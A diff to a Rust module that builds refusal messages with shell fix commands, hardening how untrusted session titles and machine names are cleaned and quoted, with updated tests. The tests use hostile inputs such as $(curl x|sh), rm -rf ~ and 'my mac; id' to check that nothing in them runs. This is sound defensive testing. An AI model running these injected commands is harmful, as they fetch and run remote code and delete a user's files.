@@ -8,7 +8,8 @@
 //!
 //! A fix's command is run as it is, pasted or by a script reading
 //! `fix_command`. Anything in it that came from someone else (a title, a
-//! sentence, a machine's name) is one single-quoted shell word
+//! sentence, a machine's name) is cleaned to one line (`lists::clean`) and
+//! made one shell word that POSIX shells and fish read alike
 //! (`shell::operand`), never put between double quotes: a title is a
 //! person's sentence, and on a chat start an unsigned one.
 //!
@@ -141,21 +142,32 @@ pub fn not_opted_in(project: &str) -> Refusal {
 /// machine that runs the work (D13, assumed).
 pub const CHAT_STARTS_A_DAY: usize = 20;
 
+/// The longest sentence the cap's fix echoes, in characters: past it the
+/// fix is bare `gruntas sessions new`, so the refusal stays one short line
+/// and one fix.
+pub const MAX_ECHOED: usize = 80;
+
 /// The person has started `cap` sessions from a chat today (D13): the one
 /// fix is to start `sentence` at a terminal, which the cap does not count.
+/// A terminal command by design: no entrance makes it a button that runs
+/// it, and no agent runs it for the person (it would start an unsigned
+/// sentence with a terminal's rights).
 pub fn at_cap(cap: usize, sentence: &str) -> Refusal {
     let sentence = crate::lists::clean(sentence);
-    Refusal::new(Failure::AtCap, format!("You started {cap} sessions from a chat today"), "Start it at a terminal", format!("gruntas sessions new {}", operand(&sentence)))
+    let command = if sentence.chars().count() > MAX_ECHOED { "gruntas sessions new".to_string() } else { format!("gruntas sessions new {}", operand(&sentence)) };
+    Refusal::new(Failure::AtCap, format!("You started {cap} sessions from a chat today"), "Start it at a terminal", command)
 }
 
 /// `machine`, where the assistant runs, is asleep.
 pub fn assistant_asleep(machine: &str) -> Refusal {
-    Refusal::new(Failure::AssistantAsleep, format!("{machine} is asleep, and the assistant runs there"), "Wake it", format!("gruntas machines wake {}", operand(machine)))
+    let machine = crate::lists::clean(machine);
+    Refusal::new(Failure::AssistantAsleep, format!("{machine} is asleep, and the assistant runs there"), "Wake it", format!("gruntas machines wake {}", operand(&machine)))
 }
 
 /// The session `title` crashed, its work kept.
 pub fn crashed(title: &str) -> Refusal {
-    Refusal::new(Failure::Crashed, format!("{title} stopped. Its work is kept"), "Pick it up again", format!("gruntas sessions attach {}", operand(title)))
+    let title = crate::lists::clean(title);
+    Refusal::new(Failure::Crashed, format!("{title} stopped. Its work is kept"), "Pick it up again", format!("gruntas sessions attach {}", operand(&title)))
 }
 
 /// Every account is out of usage, until `until` when it is known.
@@ -211,13 +223,25 @@ mod tests {
     /// single-quoted shell word in a fix: nothing in it runs.
     #[test]
     fn d18_a_fix_quotes_what_it_was_handed() {
-        let hostile = "fix \"x\" `id` $(curl x|sh); rm -rf ~ 'y'";
-        let quoted = "'fix \"x\" `id` $(curl x|sh); rm -rf ~ '\\''y'\\'''";
-        assert_eq!(crashed(hostile).fix.command, format!("gruntas sessions attach {quoted}"));
-        assert_eq!(at_cap(20, hostile).fix.command, format!("gruntas sessions new {quoted}"));
+        use crate::shell::tests::{fish_word, posix_word, HOSTILE};
+        for hostile in HOSTILE.iter().copied().filter(|h| !h.starts_with('-')) {
+            for (r, prefix) in [(crashed(hostile), "gruntas sessions attach "), (at_cap(20, hostile), "gruntas sessions new "), (assistant_asleep(hostile), "gruntas machines wake ")] {
+                let word = r.fix.command.strip_prefix(prefix).unwrap_or_else(|| panic!("{}", r.fix.command));
+                assert_eq!(posix_word(word).as_deref(), Some(hostile), "POSIX: {}", r.fix.command);
+                assert_eq!(fish_word(word).as_deref(), Some(hostile), "fish: {}", r.fix.command);
+            }
+        }
         assert_eq!(assistant_asleep("my mac; id").fix.command, "gruntas machines wake 'my mac; id'");
         assert_eq!(crashed("--all of it").fix.command, "gruntas sessions attach -- '--all of it'");
-        assert_eq!(at_cap(20, "fix\nit\u{1b}[2J").fix.command, "gruntas sessions new 'fix it[2J'", "one line, no control");
+        // One line, no control character, in all three.
+        assert_eq!(at_cap(20, "fix\nit\u{1b}[2J").fix.command, "gruntas sessions new 'fix it[2J'");
+        assert_eq!(crashed("fix\nit\u{1b}[2J").fix.command, "gruntas sessions attach 'fix it[2J'");
+        assert_eq!(assistant_asleep("stu\ndio\u{202e}").fix.command, "gruntas machines wake 'stu dio'");
+        assert_eq!(crashed("fix\nit").line, "fix it stopped. Its work is kept");
+        // A long sentence is not echoed: the fix stays one short line.
+        let long = "x ".repeat(41);
+        assert_eq!(at_cap(20, &long).fix.command, "gruntas sessions new");
+        assert_eq!(at_cap(20, &"y".repeat(MAX_ECHOED)).fix.command, format!("gruntas sessions new '{}'", "y".repeat(MAX_ECHOED)));
     }
 
     /// D19: the machine is named only when queued or asleep.
